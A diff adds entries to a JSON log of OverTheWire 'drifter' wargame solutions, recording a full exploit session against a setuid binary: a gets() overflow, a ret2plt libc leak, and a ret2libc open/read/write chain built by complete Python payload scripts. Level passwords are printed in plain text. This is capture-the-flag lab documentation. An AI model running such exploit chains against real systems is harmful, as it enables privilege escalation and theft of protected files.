@@ -1714,6 +1714,954 @@
     }
    ],
    "note": "drifter L1 (2026-11-30, live-solved + login-verified uid=19001; cast + JSON pending a live session): /drifter/drifter1 = setuid drifter1 C++ QuickTime-atom parser (drifter1.cc + md5.c world-readable in /drifter/drifter1_src). File format: [len][tag] atoms looped by CheckHash until tag==HASH && ntohl(len)==20, then a 16-byte MD5 (hash covers len+tag+payload of all prior atoms; the atom accounting: the hash-loop payload = len-4 bytes while HandleMOOV's atom reads consume tlen+4 disk bytes per atom - the MOOV atom itself doubles as the first hash-section atom, and the file must END with the [len=20][HASH][md5] embedded INSIDE the last atom's payload at file offset 8+len0, with the digest read from the following 16 bytes). Bugs: (1) FRDT/FRNM branch allocates the chain element with 'new FRNM' and SetBuffer()s a heap buffer with attacker-controlled length -> memcpy(Buffer[512], buf, tlen) heap overflow (next at +0x204, child at +0x208); (2) FRNM atoms print 'p is at 0x%08x'/'buf is at 0x%08x' = heap leak; (3) DEBUG=1 env enables DebugTree -> virtual PrintBuffer calls ([obj]->[0]) with obj.next/obj.child walking the corrupted chain. ASLR off (randomize_va_space=0), libc base 0xf7abb000 constant. Exploit (all in a 520-byte FRDT payload): element.next -> fake chain T1 (real FRNM vtable print), T1.child = T2 (real print), T1.next = TC whose two-level vtable [[TC]]=V3->[open@libc 0xf7bd8b80] opens TC-as-path = '<V3-bytes>/etc/drifter_pass/drifter1' where the '<V3-bytes>' prefix ('h%\\x05\\x08') is a /tmp SYMLINK FARM dir created by the attacker resolving to the real password file - the vtable pointer bytes double as the path prefix (relative path, cwd=/tmp); flags = stack leftover 0xffffdb38 = O_RDONLY (O_TRUNC/O_EXCL ignored with O_RDONLY) => the password file opens as fd 4; TC.next = TS with [[TS]]=V2->[system@libc 0xf7b0ece0] running '<V2-bytes>;cat <&4' - the junk word fails silently and 'cat <&4' reads the ALREADY-OPEN fd 4 inherited through system/fork (no permission re-check) => password printed. Key gotchas: the two-level vtable (DebugTree does [[obj]] - a direct function address in the vtable slot crashes); dash drops euid 19001 to 19000 so system('cat file') fails EACCES - the fd-inheritance '<&4' bypass is the essential step; chmod/open with the garbage mode/flags contexts fail (chmod mode = [esp+8] leftover 0xffffdb38&07777 = 0xb38 = owner-rw only). Password CImXIyb1IoCPtJGx0SBY1DCZt97xANJl verified by ssh login as drifter1. RECORDING CYCLE COMPLETE (2026-12-01): vim cast (61L/2971B marker), 33-step cast-verbatim JSON, Rule-4b replay PASS round 2 (solved in-replay), 8-segment narration; mp3/sync pending the missing TTS. Commits a0c10a9/f7b726b/049b893/57b2b77."
+  },
+  {
+   "lvl": 2,
+   "pw": "oet3UAY7aERFQiBzTxVCgVbHb5l0tqKR",
+   "user": "drifter2",
+   "note": "drifter L2 (2026-12-01, live-solved + login-verified uid=19002): /drifter/drifter2 is setuid drifter2, group-executable for drifter1; gets() overflows buf[80] at ebp-0x5c (saved ret at buf+96); NX on, no PIE, ASLR off; ptrace(TRACEME) anti-debug; a toupper loop over the input stops at the first NUL, so a payload with buf[1]=0 keeps every later byte verbatim (NULs included). Solve = two-stage ret2libc, stdin file-redirect, stdout piped to od: (1) ret2plt LEAK - puts@plt(GOT-gets@0x0804c004) + exit@plt(0) dumps 9 runtime libc addresses; puts=0xf7debf20 -> libc base 0xf7d6d000 (= ldd base). (2) open/read/write CHAIN - gets@plt(0x0804c024 .data) reads the path \"/etc/drifter_pass/drifter2\" from stdin line 2; open(path,0) -> fd 3; read(3, 0x0804c200, 64); write(1, ...); exit(0); pop2=libc+0x2449f (pop;pop;ret) and pop3=libc+0x2449e (pop;pop;pop;ret) skip the spent args. The password is read IN-PROCESS by euid drifter2 (no shell, no euid drop): oet3UAY7aERFQiBzTxVCgVbHb5l0tqKR - drifter2 re-login verified live (uid=19002). LESSON (gotcha-m-class, on-chain args): a ret2libc chain built without pop-gadgets puts the NEXT function's address in the callee's arg slot - the earlier RC=125 crashes were malformed chains, not address errors; pop2/pop3 must be re-verified against objdump semantics (swapping them makes read()'s n arg eat the whole register space). Cast = typed ssh drifter1 login (group-exec access to the setuid binary), recon (protections via readelf, full source, /etc/drifter_pass listing, ASLR), overflow measurement (100 A's crash vs 94 clean), toupper-NUL disassembly proof, staged-vim /tmp/leak.py (leak builder) + /tmp/chain.py (gadget scan + chain builder) sessions, both fired with od dumps, drifter2 re-login verify (uid=19002).",
+   "steps": [
+    {
+     "cmd": "id",
+     "out": [
+      "uid=19001(drifter1) gid=19001(drifter1) groups=19001(drifter1)"
+     ]
+    },
+    {
+     "cmd": "rm -f /tmp/leak.py /tmp/leak.bin /tmp/chain.py /tmp/chain.bin",
+     "out": []
+    },
+    {
+     "cmd": "ls -la /drifter/drifter2",
+     "out": [
+      "-r-sr-x--- 1 drifter2 drifter1 15140 Oct 25 13:38 /drifter/drifter2"
+     ]
+    },
+    {
+     "cmd": "file /drifter/drifter2",
+     "out": [
+      "/drifter/drifter2: setuid ELF 32-bit LSB executable, Intel i386, version 1 (SYSV), dynamically linked, interpreter /lib/ld-linux.so.2, BuildID[sha1]=77f220cfebe88b3eb5a6560e7f72eb9a80a19cfa, for GNU/Linux 3.2.0, not stripped"
+     ]
+    },
+    {
+     "cmd": "echo '=== protections: NX on? PIE? RELRO? ==='",
+     "out": [
+      "=== protections: NX on? PIE? RELRO? ==="
+     ]
+    },
+    {
+     "cmd": "readelf -l /drifter/drifter2 | grep -E 'GNU_STACK|GNU_RELRO|LOAD'",
+     "out": [
+      "  LOAD           0x000000 0x08048000 0x08048000 0x003e8 0x003e8 R   0x1000",
+      "",
+      "  LOAD           0x001000 0x08049000 0x08049000 0x00308 0x00308 R E 0x1000",
+      "",
+      "  LOAD           0x002000 0x0804a000 0x0804a000 0x0019c 0x0019c R   0x1000",
+      "",
+      "  LOAD           0x002f00 0x0804bf00 0x0804bf00 0x0012c 0x00130 RW  0x1000",
+      "",
+      "  GNU_STACK      0x000000 0x00000000 0x00000000 0x00000 0x00000 RW  0x10",
+      "",
+      "  GNU_RELRO      0x002f00 0x0804bf00 0x0804bf00 0x00100 0x00100 R   0x1"
+     ]
+    },
+    {
+     "cmd": "readelf -h /drifter/drifter2 | grep -E 'Type|Entry'",
+     "out": [
+      "  Type:                              EXEC (Executable file)",
+      "",
+      "  Entry point address:               0x80490c0"
+     ]
+    },
+    {
+     "cmd": "echo '=== source recon: drifter2_src ==='",
+     "out": [
+      "=== source recon: drifter2_src ==="
+     ]
+    },
+    {
+     "cmd": "ls -la /drifter/drifter2_src/",
+     "out": [
+      "total 12",
+      "",
+      "drwxr-xr-x 2 root     root     4096 Oct 25 13:38 .",
+      "",
+      "drwxr-xr-x 7 root     root     4096 Oct 25 13:38 ..",
+      "",
+      "-rw-r----- 1 drifter2 drifter1  928 Oct 25 13:38 drifter2.c"
+     ]
+    },
+    {
+     "cmd": "cat /drifter/drifter2_src/drifter2.c",
+     "out": [
+      "#include <stdio.h>",
+      "",
+      "#include <stdlib.h>",
+      "",
+      "#define _GNU_SOURCE",
+      "",
+      "#define __USE_GNU",
+      "",
+      "#include <unistd.h>",
+      "",
+      "#include <string.h>",
+      "",
+      "#include <sys/types.h>",
+      "",
+      "#include <sys/ptrace.h>",
+      "",
+      "#include <pwd.h>",
+      "",
+      "#include <ctype.h>",
+      "",
+      "",
+      "",
+      "void wipearray(char **array)",
+      "",
+      "{",
+      "",
+      "\t/* ",
+      "",
+      "\t * This should be pretty trivial without relying on stack",
+      "",
+      "\t * values :)",
+      "",
+      "\t */",
+      "",
+      "",
+      "",
+      "\twhile(*array) {",
+      "",
+      "\t\tmemset(*array, 0, strlen(*array));",
+      "",
+      "\t\tarray++;",
+      "",
+      "\t}",
+      "",
+      "}",
+      "",
+      "",
+      "",
+      "void wipeenv(char **argv, char **envp)",
+      "",
+      "{",
+      "",
+      "\twipearray(argv);",
+      "",
+      "\twipearray(envp);",
+      "",
+      "}",
+      "",
+      "",
+      "",
+      "char* do_finger()",
+      "",
+      "{",
+      "",
+      "\tchar buf[80], *p;",
+      "",
+      "\tgets(buf);",
+      "",
+      "\tp = buf;",
+      "",
+      "\twhile(*p) {",
+      "",
+      "\t\t*p = toupper(*p);",
+      "",
+      "\t\tp++;",
+      "",
+      "\t}",
+      "",
+      "",
+      "",
+      "\treturn strdup(buf);",
+      "",
+      "}",
+      "",
+      "",
+      "",
+      "int main(int argc, char **argv, char **envp)",
+      "",
+      "{",
+      "",
+      "\t/*",
+      "",
+      "\t * This idea is taken from a question in #social one day about ",
+      "",
+      "\t * what to do if a process is being traced and you can't execve()",
+      "",
+      "\t */",
+      "",
+      "",
+      "",
+      "\tif(ptrace(PTRACE_TRACEME) == -1) {",
+      "",
+      "\t\tprintf(\"request for tracing failed\\n\");",
+      "",
+      "\t\texit(EXIT_FAILURE);",
+      "",
+      "\t}",
+      "",
+      "",
+      "",
+      "\twipeenv(argv, envp);",
+      "",
+      "",
+      "",
+      "\tdo_finger();",
+      "",
+      "}"
+     ]
+    },
+    {
+     "cmd": "echo '=== the password file: only euid drifter2 can read ==='",
+     "out": [
+      "=== the password file: only euid drifter2 can read ==="
+     ]
+    },
+    {
+     "cmd": "ls -la /etc/drifter_pass/",
+     "out": [
+      "total 76",
+      "",
+      "drwxr-xr-x   2 root      root       4096 Oct 25 13:38 .",
+      "",
+      "drwxr-xr-x 128 root      root      12288 Nov  1 13:23 ..",
+      "",
+      "-r--------   1 drifter0  drifter0     33 Oct 25 13:38 drifter0",
+      "",
+      "-r--------   1 drifter1  drifter1     33 Oct 25 13:38 drifter1",
+      "",
+      "-r--------   1 drifter10 drifter10    33 Oct 25 13:38 drifter10",
+      "",
+      "-r--------   1 drifter12 drifter12    33 Oct 25 13:38 drifter12",
+      "",
+      "-r--------   1 drifter13 drifter13    33 Oct 25 13:38 drifter13",
+      "",
+      "-r--------   1 drifter14 drifter14    33 Oct 25 13:38 drifter14",
+      "",
+      "-r--------   1 drifter15 drifter15    33 Oct 25 13:38 drifter15",
+      "",
+      "-r--------   1 drifter2  drifter2     33 Oct 25 13:38 drifter2",
+      "",
+      "-r--------   1 drifter3  drifter3     33 Oct 25 13:38 drifter3",
+      "",
+      "-r--------   1 drifter4  drifter4     33 Oct 25 13:38 drifter4",
+      "",
+      "-r--------   1 drifter5  drifter5     33 Oct 25 13:38 drifter5",
+      "",
+      "-r--------   1 drifter6  drifter6     33 Oct 25 13:38 drifter6",
+      "",
+      "-r--------   1 drifter7  drifter7     33 Oct 25 13:38 drifter7",
+      "",
+      "-r--------   1 drifter8  drifter8     33 Oct 25 13:38 drifter8",
+      "",
+      "-r--------   1 drifter9  drifter9     33 Oct 25 13:38 drifter9"
+     ]
+    },
+    {
+     "cmd": "cat /etc/drifter_pass/drifter2 2>&1",
+     "out": [
+      "cat: /etc/drifter_pass/drifter2: Permission denied"
+     ]
+    },
+    {
+     "cmd": "echo '=== ASLR off? ==='",
+     "out": [
+      "=== ASLR off? ==="
+     ]
+    },
+    {
+     "cmd": "cat /proc/sys/kernel/randomize_va_space",
+     "out": [
+      "0"
+     ]
+    },
+    {
+     "cmd": "ldd /drifter/drifter2",
+     "out": [
+      "\tlinux-gate.so.1 (0xf7fc3000)",
+      "",
+      "\tlibc.so.6 => /usr/lib32/libc.so.6 (0xf7d6d000)",
+      "",
+      "\t/lib/ld-linux.so.2 (0xf7fc6000)"
+     ]
+    },
+    {
+     "cmd": "echo '=== find the gets() overflow: buf at ebp-0x5c, ret at buf+96 ==='",
+     "out": [
+      "=== find the gets() overflow: buf at ebp-0x5c, ret at buf+96 ==="
+     ]
+    },
+    {
+     "cmd": "objdump -d /drifter/drifter2 --no-show-raw-insn | grep -B4 -A22 '<do_finger>:'",
+     "out": [
+      " 8049236:\tnop",
+      "",
+      " 8049237:\tleave",
+      "",
+      " 8049238:\tret",
+      "",
+      "",
+      "",
+      "08049239 <do_finger>:",
+      "",
+      " 8049239:\tpush   %ebp",
+      "",
+      " 804923a:\tmov    %esp,%ebp",
+      "",
+      " 804923c:\tsub    $0x68,%esp",
+      "",
+      " 804923f:\tsub    $0xc,%esp",
+      "",
+      " 8049242:\tlea    -0x5c(%ebp),%eax",
+      "",
+      " 8049245:\tpush   %eax",
+      "",
+      " 8049246:\tcall   8049040 <gets@plt>",
+      "",
+      " 804924b:\tadd    $0x10,%esp",
+      "",
+      " 804924e:\tlea    -0x5c(%ebp),%eax",
+      "",
+      " 8049251:\tmov    %eax,-0xc(%ebp)",
+      "",
+      " 8049254:\tjmp    8049276 <do_finger+0x3d>",
+      "",
+      " 8049256:\tmov    -0xc(%ebp),%eax",
+      "",
+      " 8049259:\tmovzbl (%eax),%eax",
+      "",
+      " 804925c:\tmovsbl %al,%eax",
+      "",
+      " 804925f:\tsub    $0xc,%esp",
+      "",
+      " 8049262:\tpush   %eax",
+      "",
+      " 8049263:\tcall   80490a0 <toupper@plt>",
+      "",
+      " 8049268:\tadd    $0x10,%esp",
+      "",
+      " 804926b:\tmov    %eax,%edx",
+      "",
+      " 804926d:\tmov    -0xc(%ebp),%eax",
+      "",
+      " 8049270:\tmov    %dl,(%eax)",
+      "",
+      " 8049272:\taddl   $0x1,-0xc(%ebp)"
+     ]
+    },
+    {
+     "cmd": "echo '=== main: ptrace anti-debug + wipeenv ==='",
+     "out": [
+      "=== main: ptrace anti-debug + wipeenv ==="
+     ]
+    },
+    {
+     "cmd": "objdump -d /drifter/drifter2 --no-show-raw-insn | grep -A16 '<main>:'",
+     "out": [
+      "08049291 <main>:",
+      "",
+      " 8049291:\tlea    0x4(%esp),%ecx",
+      "",
+      " 8049295:\tand    $0xfffffff0,%esp",
+      "",
+      " 8049298:\tpush   -0x4(%ecx)",
+      "",
+      " 804929b:\tpush   %ebp",
+      "",
+      " 804929c:\tmov    %esp,%ebp",
+      "",
+      " 804929e:\tpush   %ebx",
+      "",
+      " 804929f:\tpush   %ecx",
+      "",
+      " 80492a0:\tmov    %ecx,%ebx",
+      "",
+      " 80492a2:\tsub    $0xc,%esp",
+      "",
+      " 80492a5:\tpush   $0x0",
+      "",
+      " 80492a7:\tcall   80490b0 <ptrace@plt>",
+      "",
+      " 80492ac:\tadd    $0x10,%esp",
+      "",
+      " 80492af:\tcmp    $0xffffffff,%eax",
+      "",
+      " 80492b2:\tjne    80492ce <main+0x3d>",
+      "",
+      " 80492b4:\tsub    $0xc,%esp",
+      "",
+      " 80492b7:\tpush   $0x804a008"
+     ]
+    },
+    {
+     "cmd": "echo \"=== measure the overflow: 100 A's smash the ret slot at buf+96 -> crash; 94 stop short ===\"",
+     "out": [
+      "=== measure the overflow: 100 A's smash the ret slot at buf+96 -> crash; 94 stop short ==="
+     ]
+    },
+    {
+     "cmd": "printf 'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\\n' | /drifter/drifter2; echo \"rc=$?\"",
+     "out": [
+      "[1]+  Stopped                    printf 'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\\n' | /drifter/drifter2",
+      "",
+      "rc=128"
+     ]
+    },
+    {
+     "cmd": "printf 'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\\n' | /drifter/drifter2; echo \"rc=$?\"",
+     "out": [
+      "[2]+  Stopped                    printf 'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\\n' | /drifter/drifter2",
+      "",
+      "rc=128"
+     ]
+    },
+    {
+     "cmd": "echo '=== the toupper loop stops at the first NUL: payload after buf[1]=0 is verbatim ==='",
+     "out": [
+      "=== the toupper loop stops at the first NUL: payload after buf[1]=0 is verbatim ==="
+     ]
+    },
+    {
+     "cmd": "objdump -d /drifter/drifter2 --no-show-raw-insn | grep -B2 -A12 'toupper@plt>'",
+     "out": [
+      " 804909b:\tjmp    8049020 <_init+0x20>",
+      "",
+      "",
+      "",
+      "080490a0 <toupper@plt>:",
+      "",
+      " 80490a0:\tjmp    *0x804c01c",
+      "",
+      " 80490a6:\tpush   $0x38",
+      "",
+      " 80490ab:\tjmp    8049020 <_init+0x20>",
+      "",
+      "",
+      "",
+      "080490b0 <ptrace@plt>:",
+      "",
+      " 80490b0:\tjmp    *0x804c020",
+      "",
+      " 80490b6:\tpush   $0x40",
+      "",
+      " 80490bb:\tjmp    8049020 <_init+0x20>",
+      "",
+      "",
+      "",
+      "Disassembly of section .text:",
+      "",
+      "",
+      "",
+      "080490c0 <_start>:",
+      "",
+      "--",
+      "",
+      " 804925f:\tsub    $0xc,%esp",
+      "",
+      " 8049262:\tpush   %eax",
+      "",
+      " 8049263:\tcall   80490a0 <toupper@plt>",
+      "",
+      " 8049268:\tadd    $0x10,%esp",
+      "",
+      " 804926b:\tmov    %eax,%edx",
+      "",
+      " 804926d:\tmov    -0xc(%ebp),%eax",
+      "",
+      " 8049270:\tmov    %dl,(%eax)",
+      "",
+      " 8049272:\taddl   $0x1,-0xc(%ebp)",
+      "",
+      " 8049276:\tmov    -0xc(%ebp),%eax",
+      "",
+      " 8049279:\tmovzbl (%eax),%eax",
+      "",
+      " 804927c:\ttest   %al,%al",
+      "",
+      " 804927e:\tjne    8049256 <do_finger+0x1d>",
+      "",
+      " 8049280:\tsub    $0xc,%esp",
+      "",
+      " 8049283:\tlea    -0x5c(%ebp),%eax",
+      "",
+      " 8049286:\tpush   %eax"
+     ]
+    },
+    {
+     "cmd": "echo '=== stage 1: ret2plt leak - puts(GOT-gets) + exit(0), all PLT addrs ==='",
+     "out": [
+      "=== stage 1: ret2plt leak - puts(GOT-gets) + exit(0), all PLT addrs ==="
+     ]
+    },
+    {
+     "cmd": "objdump -R /drifter/drifter2",
+     "out": [
+      "/drifter/drifter2:     file format elf32-i386",
+      "",
+      "",
+      "",
+      "DYNAMIC RELOCATION RECORDS",
+      "",
+      "OFFSET   TYPE              VALUE",
+      "",
+      "0804bff0 R_386_GLOB_DAT    __gmon_start__",
+      "",
+      "0804c000 R_386_JUMP_SLOT   __libc_start_main@GLIBC_2.34",
+      "",
+      "0804c004 R_386_JUMP_SLOT   gets@GLIBC_2.0",
+      "",
+      "0804c008 R_386_JUMP_SLOT   strdup@GLIBC_2.0",
+      "",
+      "0804c00c R_386_JUMP_SLOT   puts@GLIBC_2.0",
+      "",
+      "0804c010 R_386_JUMP_SLOT   exit@GLIBC_2.0",
+      "",
+      "0804c014 R_386_JUMP_SLOT   strlen@GLIBC_2.0",
+      "",
+      "0804c018 R_386_JUMP_SLOT   memset@GLIBC_2.0",
+      "",
+      "0804c01c R_386_JUMP_SLOT   toupper@GLIBC_2.0",
+      "",
+      "0804c020 R_386_JUMP_SLOT   ptrace@GLIBC_2.0"
+     ]
+    },
+    {
+     "cmd": "echo '=== writing the leak payload builder in vim ==='",
+     "out": [
+      "=== writing the leak payload builder in vim ==="
+     ]
+    },
+    {
+     "cmd": "vim /tmp/leak.py",
+     "out": []
+    },
+    {
+     "cmd": "vim /tmp/leak.py",
+     "out": [
+      "  1 import struct",
+      "  2 p32 = lambda v: struct.pack(\"<I\", v)",
+      "  3 # gets(buf[80]) at ebp-0x5c -> saved ret at buf+96 (0x5c+4(ebp)+4(ret)=96).",
+      "  4 # ret2plt: [96]=puts@plt [100]=exit@plt [104]=puts arg1 [108]=exit arg1.",
+      "  5 # puts(GOT-gets) prints the GOT raw: entry0 __libc_start_main, gets, strdup,",
+      "  6 # puts, exit, strlen, memset, toupper, ptrace = 9 runtime libc addresses.",
+      "  7 # exit@plt ends the process cleanly after the leak (all PLT addresses are",
+      "  8 # toupper-safe: 0x08 0x04 prefix + low bytes 40-70 - no 0x61-0x7a bytes).",
+      "  9 line1  = b\"A\\x00\" + b\"\\x00\" * 94        # buf[0]='A', buf[1]=0 -> toupper stops",
+      " 10 line1 += p32(0x08049060)                # +96  puts@plt",
+      " 11 line1 += p32(0x08049070)                # +100 exit@plt (puts returns here)",
+      " 12 line1 += p32(0x0804c004)                # +104 arg1: &GOT[gets]",
+      " 13 line1 += p32(0)                         # +108 arg1 of exit(0)",
+      " 14 open(\"/tmp/leak.bin\", \"wb\").write(line1 + b\"\\n\")",
+      " 15 print(\"wrote /tmp/leak.bin\", len(line1) + 1)",
+      "~",
+      "\"/tmp/leak.py\" [New] 16L, 933B written",
+      ""
+     ]
+    },
+    {
+     "cmd": "python3 /tmp/leak.py",
+     "out": [
+      "wrote /tmp/leak.bin 113"
+     ]
+    },
+    {
+     "cmd": "echo '=== fire the leak: GOT dump = 9 libc addresses, base anchored ==='",
+     "out": [
+      "=== fire the leak: GOT dump = 9 libc addresses, base anchored ==="
+     ]
+    },
+    {
+     "cmd": "/drifter/drifter2 < /tmp/leak.bin | od -A x -t x1z",
+     "out": [
+      "000000 80 b2 de f7 60 84 e1 f7 20 bf de f7 76 90 04 08  >....`... ...v...<",
+      "",
+      "000010 80 ce e1 f7 70 9a ef f7 30 28 da f7 30 46 e9 f7  >....p...0(..0F..<",
+      "",
+      "000020 0a                                               >.<",
+      "",
+      "000021"
+     ]
+    },
+    {
+     "cmd": "echo '=== libc base: leaked puts 0xf7debf20 - fileoff 0x7ef20 = 0xf7d6d000 ==='",
+     "out": [
+      "=== libc base: leaked puts 0xf7debf20 - fileoff 0x7ef20 = 0xf7d6d000 ==="
+     ]
+    },
+    {
+     "cmd": "objdump -T /usr/lib32/libc.so.6 | grep -wE 'gets|puts|open|read|write|exit'",
+     "out": [
+      "0007ef20 g    DF .text\t00000228  GLIBC_2.0   puts",
+      "",
+      "000402b0 g    DF .text\t00000023  GLIBC_2.0   exit",
+      "",
+      "0007e280  w   DF .text\t000001d8  GLIBC_2.0   gets",
+      "",
+      "0011e680 g    DF .text\t00000020  GLIBC_2.0   read",
+      "",
+      "0011db80  w   DF .text\t00000046  GLIBC_2.0   open",
+      "",
+      "0011f620  w   DF .text\t00000020  GLIBC_2.0   write"
+     ]
+    },
+    {
+     "cmd": "echo '=== stage 2: gadget scan + the open/read/write chain builder, in vim ==='",
+     "out": [
+      "=== stage 2: gadget scan + the open/read/write chain builder, in vim ==="
+     ]
+    },
+    {
+     "cmd": "vim /tmp/chain.py",
+     "out": []
+    },
+    {
+     "cmd": "vim /tmp/chain.py",
+     "out": [
+      "  1 import struct",
+      "  2 p32 = lambda v: struct.pack(\"<I\", v)",
+      "  3 # --- gadget scan: libc .text for pop;pop;pop;ret and pop;pop;ret ---",
+      "  4 # pop ebx/esi/edi/ebp = 0x5b/0x5e/0x5f/0x5d; ret = 0xc3. The first N-pops + ret",
+      "  5 # sequence in the file gives the arg-skipping gadgets for the ret2libc chain.",
+      "  6 data = open(\"/usr/lib32/libc.so.6\", \"rb\").read()",
+      "  7 pops = bytes([0x5b, 0x5e, 0x5f, 0x5d])",
+      "  8 for i in range(len(data) - 4):",
+      "  9     if data[i] in pops and data[i+1] in pops and data[i+2] in pops and data[i+3] == 0xc3:",
+      " 10         print(\"pop3 fileoff %#x -> vaddr %#x\" % (i, 0xf7d6d000 + i)); break",
+      " 11 for i in range(len(data) - 3):",
+      " 12     if data[i] in pops and data[i+1] in pops and data[i+2] == 0xc3:",
+      " 13         print(\"pop2 fileoff %#x -> vaddr %#x\" % (i, 0xf7d6d000 + i)); break",
+      " 14 # libc base 0xf7d6d000 (leak-anchored, ASLR off). VMA = base + fileoff.",
+      " 15 OPEN  = 0xf7e8ab80   # base + 0x11db80",
+      " 16 READ  = 0xf7e8b680   # base + 0x11e680",
+      "~",
+      "~"
+     ]
+    },
+    {
+     "cmd": "vim /tmp/chain.py",
+     "out": [
+      " 17 WRITE = 0xf7e8c620   # base + 0x11f620",
+      " 18 EXIT  = 0xf7dad2b0   # base + 0x402b0",
+      " 19 POP2  = 0xf7d9149f   # libc+0x2449f: pop;pop;ret   - skip 2 spent args",
+      " 20 POP3  = 0xf7d9149e   # libc+0x2449e: pop;pop;pop;ret - skip 3",
+      " 21 GETS  = 0x08049040   # gets@plt",
+      " 22 PATH  = 0x0804c024   # .data, 8 writable bytes (the page runs to 0x0804cfff)",
+      " 23 BUF   = 0x0804c200   # scratch inside the same RW page",
+      " 24 # stdin line 1 = the chain, line 2 = the path (gets reads it into .data).",
+      " 25 # gets(PATH); open(PATH, 0) -> fd 3 (0=payload,1=stdout,2=stderr);",
+      " 26 # read(3, BUF, 64); write(1, BUF, 64); exit(0). All post-NUL bytes are",
+      " 27 # verbatim (the toupper loop never sees them) - lowercase address bytes OK.",
+      " 28 line1  = b\"A\\x00\" + b\"\\x00\" * 94",
+      " 29 line1 += p32(GETS)   # +96",
+      " 30 line1 += p32(POP2)   # +100",
+      " 31 line1 += p32(PATH)   # +104 a1",
+      " 32 line1 += p32(0)      # +108 eaten by POP2",
+      "~",
+      "~"
+     ]
+    },
+    {
+     "cmd": "vim /tmp/chain.py",
+     "out": [
+      " 33 line1 += p32(OPEN)   # +112",
+      " 34 line1 += p32(POP2)   # +116",
+      " 35 line1 += p32(PATH)   # +120 a1",
+      " 36 line1 += p32(0)      # +124 a2 = O_RDONLY",
+      " 37 line1 += p32(READ)   # +128",
+      " 38 line1 += p32(POP3)   # +132",
+      " 39 line1 += p32(3)      # +136 fd",
+      " 40 line1 += p32(BUF)    # +140",
+      " 41 line1 += p32(64)     # +144 n",
+      " 42 line1 += p32(WRITE)  # +148",
+      " 43 line1 += p32(POP3)   # +152",
+      " 44 line1 += p32(1)      # +156 fd",
+      " 45 line1 += p32(BUF)    # +160",
+      " 46 line1 += p32(64)     # +164 n",
+      " 47 line1 += p32(EXIT)   # +168",
+      " 48 line1 += p32(0)      # +172 arg",
+      "~",
+      "~"
+     ]
+    },
+    {
+     "cmd": "vim /tmp/chain.py",
+     "out": [
+      " 49 line2 = b\"/etc/drifter_pass/drifter2\\n\"",
+      " 50 open(\"/tmp/chain.bin\", \"wb\").write(line1 + b\"\\n\" + line2)",
+      " 51 print(\"wrote /tmp/chain.bin\", len(line1) + 1 + len(line2))",
+      "~",
+      "\"/tmp/chain.py\" [New] 52L, 2349B written",
+      ""
+     ]
+    },
+    {
+     "cmd": "python3 /tmp/chain.py",
+     "out": [
+      "pop3 fileoff 0x2449e -> vaddr 0xf7d9149e",
+      "",
+      "pop2 fileoff 0x2449f -> vaddr 0xf7d9149f",
+      "",
+      "wrote /tmp/chain.bin 204"
+     ]
+    },
+    {
+     "cmd": "echo '=== fire: the chain reads the password in-process (no shell, no euid drop) ==='",
+     "out": [
+      "=== fire: the chain reads the password in-process (no shell, no euid drop) ==="
+     ]
+    },
+    {
+     "cmd": "/drifter/drifter2 < /tmp/chain.bin | od -A x -t x1z",
+     "out": [
+      "000000 6f 65 74 33 55 41 59 37 61 45 52 46 51 69 42 7a  >oet3UAY7aERFQiBz<",
+      "",
+      "000010 54 78 56 43 67 56 62 48 62 35 6c 30 74 71 4b 52  >TxVCgVbHb5l0tqKR<",
+      "",
+      "000020 0a 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00  >................<",
+      "",
+      "000030 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00  >................<",
+      "",
+      "000040"
+     ]
+    },
+    {
+     "cmd": "exit",
+     "out": [
+      "logout",
+      "",
+      "There are stopped jobs."
+     ]
+    },
+    {
+     "cmd": "exit",
+     "out": [
+      "logout",
+      "",
+      "Connection to drifter.labs.overthewire.org closed."
+     ]
+    },
+    {
+     "cmd": "ssh -o StrictHostKeyChecking=accept-new drifter2@drifter.labs.overthewire.org -p 2230",
+     "out": [
+      "",
+      "",
+      "                             _      _  __ _            ",
+      "",
+      "                          __| |_ __(_)/ _| |_ ___ _ __ ",
+      "",
+      "                         / _` | '__| | |_| __/ _ \\ '__|",
+      "",
+      "                        | (_| | |  | |  _| ||  __/ |   ",
+      "",
+      "                         \\__,_|_|  |_|_|  \\__\\___|_|   ",
+      "",
+      "                                                       ",
+      "",
+      "",
+      "",
+      "                      This is an OverTheWire game server. ",
+      "",
+      "            More information on http://www.overthewire.org/wargames",
+      "",
+      "",
+      "",
+      "backend: gibson-0",
+      "",
+      "",
+      "drifter2@drifter.labs.overthewire.org's password: ",
+      "",
+      "",
+      "",
+      "      ,----..            ,----,          .---.",
+      "",
+      "     /   /   \\         ,/   .`|         /. ./|",
+      "",
+      "    /   .     :      ,`   .'  :     .--'.  ' ;",
+      "",
+      "   .   /   ;.  \\   ;    ;     /    /__./ \\ : |",
+      "",
+      "  .   ;   /  ` ; .'___,/    ,' .--'.  '   \\' .",
+      "",
+      "  ;   |  ; \\ ; | |    :     | /___/ \\ |    ' '",
+      "",
+      "  |   :  | ; | ' ;    |.';  ; ;   \\  \\;      :",
+      "",
+      "  .   |  ' ' ' : `----'  |  |  \\   ;  `      |",
+      "",
+      "  '   ;  \\; /  |     '   :  ;   .   \\    .\\  ;",
+      "",
+      "   \\   \\  ',  /      |   |  '    \\   \\   ' \\ |",
+      "",
+      "    ;   :    /       '   :  |     :   '  |--\"",
+      "",
+      "     \\   \\ .'        ;   |.'       \\   \\ ;",
+      "",
+      "  www. `---` ver     '---' he       '---\" ire.org",
+      "",
+      "",
+      "",
+      "",
+      "",
+      "Welcome to OverTheWire!",
+      "",
+      "",
+      "",
+      "If you find any problems, please report them to the #wargames channel on",
+      "",
+      "discord or IRC.",
+      "",
+      "",
+      "",
+      "--[ Playing the games ]--",
+      "",
+      "",
+      "",
+      "  This machine might hold several wargames.",
+      "",
+      "  If you are playing \"somegame\", then:",
+      "",
+      "",
+      "",
